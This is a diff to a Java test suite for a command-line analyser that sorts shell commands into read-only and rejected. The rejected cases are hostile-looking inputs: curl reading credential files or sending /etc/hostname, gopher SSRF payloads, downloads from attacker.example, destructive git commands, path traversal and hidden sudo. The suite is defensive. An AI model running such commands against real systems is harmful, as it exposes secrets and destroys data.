@@ -667,11 +667,41 @@ class PosixCommandLineGrammarTest {
             reads("awk -- --posix '{print $1}' /etc/hosts", "awk"),
             reads("awk --assign=x=1 -v y=2 -F: '{print $1}' /etc/hosts", "awk"),
             reads("tar -- --verbose -tf a.tar", "tar"),
-            reads("git -- --version", "git"),
+            reads("git diff -- --version", "git"),
             reads("git log --format=%H", "git"),
-            reads("curl -- --version https://example.com", "curl"),
+            reads("git --version", "git"),
+            reads("git --no-pager status", "git"),
+            reads("git show HEAD --stat", "git"),
+            reads("git rev-parse --show-toplevel", "git"),
+            reads("git describe --tags", "git"),
+            reads("git ls-files", "git"),
+            reads("git ls-tree HEAD", "git"),
+            reads("git cat-file -p HEAD", "git"),
+            reads("git blame README.md", "git"),
+            reads("git shortlog -sn", "git"),
+            reads("git rev-list --count HEAD", "git"),
+            reads("git merge-base main develop", "git"),
+            reads("git for-each-ref", "git"),
+            reads("git name-rev HEAD", "git"),
+            reads("git version", "git"),
+            reads("git help", "git"),
+            reads("git help -a", "git"),
+            reads("git help --all", "git"),
+            reads("git help -g", "git"),
+            reads("git help --guides", "git"),
+            reads("git", "git"),
+            reads("curl -- https://example.com", "curl"),
+            reads("curl --version", "curl"),
+            reads("curl --help", "curl"),
+            reads("curl -V", "curl"),
+            reads("curl -h", "curl"),
+            reads("curl -sV", "curl"),
             reads("curl -sSL https://example.com", "curl"),
+            reads("curl -H 'Accept: application/json' -m 5 --user-agent probe http://example.com", "curl"),
+            reads("curl --header 'Accept: text/plain' --header='X-Mode: check' -H'X-Pin: 1' https://example.com", "curl"),
+            reads("curl -sH 'Accept: */*' -m5 https://example.com", "curl"),
             reads("wget --version https://example.com", "wget"),
+            reads("wget --spider -- https://example.com", "wget"),
             reads("sort -- --reverse /etc/hosts", "sort"),
             reads("rsync --dry-run -- -a b", "rsync"),
             reads("rsync -avzn src dst", "rsync"),
@@ -780,6 +810,34 @@ class PosixCommandLineGrammarTest {
             "find /tmp -exec 'sudo id' \\;",
             "find /tmp -exec echo sudo \\;",
             "git --unknown-flag",
+            "git -- --version",
+            "git --no-pager",
+            "git clean -fd",
+            "git rm -rf .",
+            "git reset HEAD~1",
+            "git checkout -- .",
+            "git push origin main",
+            "git clone https://example.com/repo /tmp/out",
+            "git bundle create /tmp/out.bundle HEAD",
+            "git init /tmp/newrepo",
+            "git branch -D main",
+            "git tag v9.9.9",
+            "git help -w status",
+            "git help --web status",
+            "curl -H @/etc/hostname https://example.com",
+            "curl -H '@/etc/hostname' https://example.com",
+            "curl -H ' @/etc/hostname' https://example.com",
+            "curl -H@/etc/hostname https://example.com",
+            "curl -sH @/etc/hostname https://example.com",
+            "curl -sH@/etc/hostname https://example.com",
+            "curl --header @/etc/hostname https://example.com",
+            "curl --header=@/etc/hostname https://example.com",
+            "curl --header='' https://example.com",
+            "curl -H",
+            "curl --header",
+            "curl --max-time",
+            "curl -m",
+            "curl -b /etc/hosts https://example.com",
             "rsync -v --bogus a b"
         ));
 
@@ -889,5 +947,149 @@ class PosixCommandLineGrammarTest {
             assertThat(analysis.usesSudo()).as(expected.line()).isFalse();
             assertThat(analysis.names()).as(expected.line()).containsExactlyElementsOf(expected.names());
         }
+        assertThat(analyze("git").isComplete()).isTrue();
+        assertThat(analyze("git help --all").isComplete()).isTrue();
+        assertThat(analyze("curl - https://example.com").isComplete()).isFalse();
+        assertThat(analyze("curl -H '' https://example.com").isComplete()).isFalse();
+        assertIncomplete(List.of(
+            "git help status",
+            "git help -- status",
+            "git help -w status",
+            "git --help status",
+            "git status --help",
+            "git log --help",
+            "git diff --help",
+            "git show --help",
+            "git status --help=web",
+            "curl -- --version https://example.com",
+            "curl file:///proc/self/environ",
+            "curl file:///etc/%73hadow",
+            "curl -- file:///etc/passwd",
+            "curl gopher://127.0.0.1:6379/_FLUSHALL",
+            "curl dict://127.0.0.1:11211/stats",
+            "curl smtp://127.0.0.1:25",
+            "curl tftp://127.0.0.1/boot",
+            "curl ldap://127.0.0.1/cn=root",
+            "curl smb://127.0.0.1/share",
+            "curl ftp://example.com/a",
+            "curl sftp://example.com/a",
+            "curl telnet://127.0.0.1:23",
+            "curl example.com",
+            "curl https://",
+            "curl https:///path",
+            "curl http://?q=1",
+            "curl http://#frag",
+            "curl 'http:// host'",
+            "curl ''",
+            "curl -s",
+            "curl -AV",
+            "curl -HV",
+            "wget --spider file:///etc/passwd",
+            "wget --spider -- ftp://example.com/a",
+            "wget --spider example.com",
+            "git --paginate log",
+            "git log --paginate",
+            "git diff /etc/hosts /dev/null",
+            "git diff -- /etc/hosts /dev/null",
+            "git log -O/etc/shadow",
+            "tar -tf attacker.example:/a.tar",
+            "tar -tf user@attacker.example:a.tar",
+            "tar --list --file=attacker.example:a.tar",
+            "rsync -n user@attacker.example:/tmp/src /tmp/dst",
+            "rsync --list-only attacker.example::mod",
+            "curl 'http://example.com\u00A0-o\u00A0out.txt'"));
+
+        assertReadsCompletely(List.of(
+            reads("tar --force-local -tf host:a.tar", "tar"),
+            reads("tar --force-local --list --file=host:a.tar", "tar")));
+
+        for (String shellSudo : List.of(
+            "sh -c -e 'sudo id'",
+            "bash -c -- 'sudo id'",
+            "bash -o errexit -c 'sudo id'"
+        )) {
+            CommandLineAnalysis analysis = analyze(shellSudo);
+            assertThat(analysis.usesSudo()).as(shellSudo).isTrue();
+        }
+    }
+
+    @Test
+    @DisplayName("Shell -o/+o/-O/+O option boundaries, duplicate -c, wget bare dash, and tar/git/rsync operand rules enforce fail-closed invariants")
+    void shellOptionsAndSharedUtilityOperandBoundaries() {
+        assertReadsCompletely(List.of(
+            reads("sh +o errexit -c 'ls'", "sh", "ls"),
+            reads("bash -O extglob -c 'ls'", "bash", "ls"),
+            reads("tar -t -", "tar"),
+            reads("tar -", "tar"),
+            reads("tar tv", "tar"),
+            reads("tar tvf a.tar member:1", "tar"),
+            reads("tar --list --file a.tar", "tar"),
+            reads("tar --force-local --list --file host:a.tar", "tar"),
+            reads("tar -tfa.tgz", "tar"),
+            reads("tar --force-local -tfhost:a.tgz", "tar"),
+            reads("tar --force-local -t host:a.tar", "tar"),
+            reads("tar -tf host:a.tar --force-local", "tar"),
+            reads("tar -t -Cdir --force-local -f host:a.tar", "tar"),
+            reads("tar -t --directory dir --force-local -f host:a.tar", "tar"),
+            reads("tar -tf --force-local", "tar"),
+            reads("git status -", "git"),
+            reads("git diff -- fileA", "git"),
+            reads("git diff HEAD", "git")
+        ));
+
+        for (Reads shellSudo : List.of(
+            reads("bash +o errexit -c 'sudo id'", "bash", "sudo", "id"),
+            reads("bash +O extglob -c 'sudo id'", "bash", "sudo", "id")
+        )) {
+            CommandLineAnalysis analysis = analyze(shellSudo.line());
+            assertThat(analysis.isComplete()).as(shellSudo.line()).isTrue();
+            assertThat(analysis.usesSudo()).as(shellSudo.line()).isTrue();
+            assertThat(analysis.names()).as(shellSudo.line()).containsExactlyElementsOf(shellSudo.names());
+        }
+
+        for (String shellSudoIncomplete : List.of(
+            "bash -o $OPT -c 'sudo id'",
+            "bash +O $OPT -c 'sudo id'",
+            "sh -c -c 'sudo id'"
+        )) {
+            CommandLineAnalysis analysis = analyze(shellSudoIncomplete);
+            assertThat(analysis.isComplete()).as(shellSudoIncomplete).isFalse();
+            assertThat(analysis.usesSudo()).as(shellSudoIncomplete).isTrue();
+        }
+
+        assertIncomplete(List.of(
+            "wget --spider - https://example.com",
+            "sh -O extglob -c 'ls'",
+            "sh +O extglob -c 'ls'",
+            "bash -o",
+            "bash -O",
+            "bash -ec -c 'ls'",
+            "tar --list --file attacker.example:a.tar",
+            "tar -tfhost:a.tgz",
+            "tar Ftf a.tar",
+            "tar Ttf a.tar",
+            "tar -t attacker.example:a.tar",
+            "tar -t --directory --force-local -f attacker.example:a.tar",
+            "tar -tf attacker.example:a.tar --directory --force-local",
+            "tar -t -C --force-local -f attacker.example:a.tar",
+            "tar -tf attacker.example:a.tar -C --force-local",
+            "tar -tC --force-local -f attacker.example:a.tar",
+            "tar tCf --force-local attacker.example:a.tar",
+            "tar -t -C -- -f attacker.example:a.tar",
+            "git diff fileA fileB",
+            "git diff -- a.txt b.txt",
+            "git diff -- sub/a.txt sub/b.txt",
+            "git diff a.txt -- b.txt",
+            "git diff HEAD -- fileA fileB",
+            "git diff -- '~/secret'",
+            "git diff -- '\\secret'",
+            "git diff -- ..",
+            "git diff -- ../secret",
+            "git diff -- '..\\secret'",
+            "git diff -- ./secret",
+            "git diff -- '.\\secret'",
+            "rsync --list-only rsync://attacker.example/mod",
+            "rsync -n RSYNC://attacker.example/mod /tmp/dst"
+        ));
     }
 }
